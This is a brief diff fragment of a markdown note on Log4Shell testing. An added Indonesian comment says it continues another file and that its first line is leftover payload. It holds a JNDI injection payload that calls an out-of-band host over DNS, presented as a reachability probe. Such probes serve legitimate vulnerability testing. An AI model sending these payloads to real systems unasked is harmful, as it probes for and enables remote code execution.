@@ -1,3 +1,5 @@
+# Lanjutan framework-a.md — baca keduanya berurutan. Baris pertama adalah sisa payload, bukan awal file.
+
 }://x.oast.site/a}
 # ${jndi:dns://x.oast.site/a}   (DNS-only — proves reachability even if LDAP egress is blocked)
 ```
